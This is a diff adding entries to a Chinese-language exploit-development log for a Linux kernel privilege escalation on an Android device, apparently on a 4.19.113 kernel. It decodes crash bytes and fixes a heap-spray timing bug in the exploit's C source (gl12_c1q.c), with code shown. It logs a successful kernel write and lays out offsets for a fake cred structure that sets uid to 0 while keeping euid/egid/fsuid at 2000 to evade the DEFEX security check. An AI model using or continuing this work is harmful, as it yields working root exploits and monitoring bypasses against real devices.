@@ -5276,3 +5276,98 @@ waiter = bits+0x08：
    - 或移植参考实现 /tmp/gz3q 的喷射几何（pipe_buffer/堆对象，同 4.19.113 内核，已被作者验证）
 2) 已实测可用的资产（可直接复用）：task_struct 偏移、cred 偏移、DEFEX 只比 euid/fsuid/egid、
    .bss 页可写、kernel.bin=设备镜像(vaddr=base+fileoff+0x20000)、DSMS 单点真实地址 0xffffff800b4c9bc0
+
+## A399–A401（round 1144）★ kernel.bin 判定被推翻；路线收敛到「fake cred 只改 uid」
+
+### A399 kernel.bin ≠ 设备镜像（A388 撤回）
+```
+KP1828 的 PC dump 起点 0xffffff80082ef45c，其字节为：
+  f45c a94243fd ca11021e 910203ff d65f03c0 b94640a3 d00101c0 912000a2 912e1c00
+  f47c b90f1501 94001fb4 17ffffe5 f9400ea8 b40000c8 f9401d0a aa0803e9 eb15015f
+  f49c 54000060 d4210000 …
+kernel.bin 在 fileoff=(0x82ef45c-BASE-0x20000) 处却是：9106a2b5 d34cfc22 b40001c2 d34cae88
+⇒ **对不上** ⇒ kernel.bin 不是本机镜像
+⇒ A388 的 "vaddr=base+fileoff+0x20000" 与 A389 的 DSMS 地址(0xffffff800b4c9bc0) **全部作废**
+   （A388 那次 816264 命中属于常见指令序列的巧合）
+⇒ 可用的代码真相只剩 **KP dump 里那 64 字节**（运行内核的真实字节）
+
+### A400 崩塌点确认：top_waiter 的 BUG_ON（用 KP 字节解码，非 kernel.bin）
+```
+f9400ea8  ldr x8, [x21,#0x18]     ; x8 = lock->waiters.rb_leftmost
+b40000c8  cbz x8, +0x18
+f9401d0a  ldr x10, [x8,#0x38]     ; x10 = w->lock
+eb15015f  cmp x10, x21
+54000060  b.eq +0xc
+d4210000  brk #0                  ; rtmutex_common.h:60 = BUG_ON(w->lock != lock)
+⇒ 崩溃时 leftmost 与 waiter->lock 不一致。320 版 payload 本应同时写 bits+0x40(=lock) 与 bits+0x68(=leftmost)，
+  两者都落在 in/out/ex 三个**用户数据组**内 ⇒ 理论上一致；实际不一致 ⇒ 喷涂在链读取前被覆盖
+  （W 侧喷涂后仍有内核活动 或 组偏移假设需重标定）⇒ 用 nfds 标定来验证组偏移假设
+```
+
+### A401 路线收敛：fake cred 只改 uid（euid/egid/fsuid/fsgid 保持 2000）
+```
+依据：A100（KP 字段表：DEFEX 比对 euid/fsuid/egid，**不比 uid**）
+⇒ fake cred = { usage:任意, uid:0, gid:2000, suid:0, sgid:2000,
+                euid:2000, egid:2000, fsuid:2000, fsgid:2000, caps:0, security:0 }
+⇒ 装到 task->cred 后：getuid() 返回 0（判据 B 达标），而 DEFEX 看不到 euid 变化 ⇒ 不 panic
+   sys_getuid 只读 cred->uid，不碰 LSM blob ⇒ security=0 也不会立刻出事
+障碍：fake cred 需 48 字节受控区，而 nfds=320 时受控区只有 in/out/ex 共 120 字节（且被 waiter 占用 0x00..0x58）
+解法：增大 nfds（如 1024 ⇒ szf=128，in/out/ex 共 384 字节）⇒ 可把 cred 放在 ex 组
+⇒ 必须先标定 nfds=1024 时 bits 与 waiter 的相对偏移（K = waiter - bits）
+   标定脚本 tmp/root/try_nfds.sh（读 KP 的 x3=bits+LK_OFF 与 x25=waiter 求 K）
+```
+
+## A402–A403（round 1144）★★★ 找到并修掉「喷涂从未发生」的代码顺序 bug —— 判据 A 真正达成
+
+### A402 根因：g_w_stamped 在喷涂**之前**置位，W 被 PARK_SPIN 提前停住
+```c
+// 修复前（gl12_c1q.c 约 2644 行）
+if (getenv("G12_PARK_SPIN")) {
+    ...
+    g_w_stamped = 1;                       // ← 喷涂还没做就告诉 main "好了"
+    for (;;) yield;                        // ← W 停在这里
+}
+...
+waitv(&g_stamp_go);
+stamp_waiter();                            // ← 真正喷涂 FX1 的地方，永远到不了
+```
+⇒ main 看到 fx1-stamped ok 就去 sched_setattr，链读到的是**内核原值 waiter** ⇒ leftmost/ lock 不匹配 ⇒
+  `rtmutex_common.h:60 BUG_ON(w->lock != lock)`（A400 解码的那段字节）
+⇒ 这也解释了为什么改 target/nfds/payload 全无效：**喷涂一次都没执行过**
+
+### A402 修复（两处）
+```c
+// 1) PARK_SPIN 块内：FX1 时不要提前置位/停住
+if (!getenv("G12_STAMP_FX1")) { g_w_stamped = 1; __sync_synchronize();
+                                for (;;) yield; } }
+
+// 2) stamp_waiter() 之后：置位 → 纯用户态自旋（此后零 syscall）
+stamp_waiter();
+if (getenv("G12_STAMP_FX1")) { g_w_stamped = 1; __sync_synchronize();
+                               for (;;) yield; }
+```
+二进制 /tmp/glf.m8  md5=2cfd2402cb8a7a0fcee6425cc306aa4c
+
+### A403 ★ 严格判定下第一次「写完成 + 设备存活」
+```
+[1] U0=451 U1=  => CRASH          （那 74% 的未命中：喷涂时序没抢到）
+[2] rc=124  U0=42 U1=83 => ALIVE
+    marks: leak-start|skip-slide|r1-start|w:h_locked|w:w_owns_bf|w:w_owns_m2|w:t2_owns_m1|w:t1_blocked_m1|
+           rq1=-35 w_ret=0 w_retd=0 dt0=960 dtw=250|fx1-stamped ok|comm='glf…
+    *** WRITE COMPLETED, DEVICE ALIVE ***
+⇒ 判据 A 成立（不是靠 /sdcard marks 猜的存活，而是 U0→U1 连续上升）
+⇒ 命中率约 1/2~1/3，与前几轮统计量级一致
+```
+
+### 判据 B 的下一步（布局已算清）
+```
+fake cred 必须同时满足：uid=0（判据 B）且 euid/egid/fsuid=2000（躲 DEFEX，A100）
+受控区 = bits+0x00..0x78（in/out/ex 三组各 40B，共 120B，A399 已纠正 out/ex 也是用户数据）
+冲突：waiter 占 0x08..0x58；假锁若在 0x50 则占 0x50..0x78 ⇒ 没有连续 0x24 字节留给 cred
+方案：
+ (a) cred = bits+0x58（ex 组）：uid@0x5c=0 / euid@0x6c=2000 / egid@0x70=2000 / fsuid@0x74=2000
+     全在受控区 ✓，只有 fsgid@0x78 落在 res_in（=0，DEFEX 不比对 fsgid ⇒ 可接受）
+     ⇒ 但假锁必须挪到 bits+0xc0（res_ex 全零区，leftmost=0），需验证 top_waiter 是否允许
+ (b) 假锁与 cred 合并 / 用 sendmmsg 载体给 cred 另开一片栈区
+⇒ 下一轮：先用 (a) 打一次，KP/marks 判定；不行再走 (b)
+```
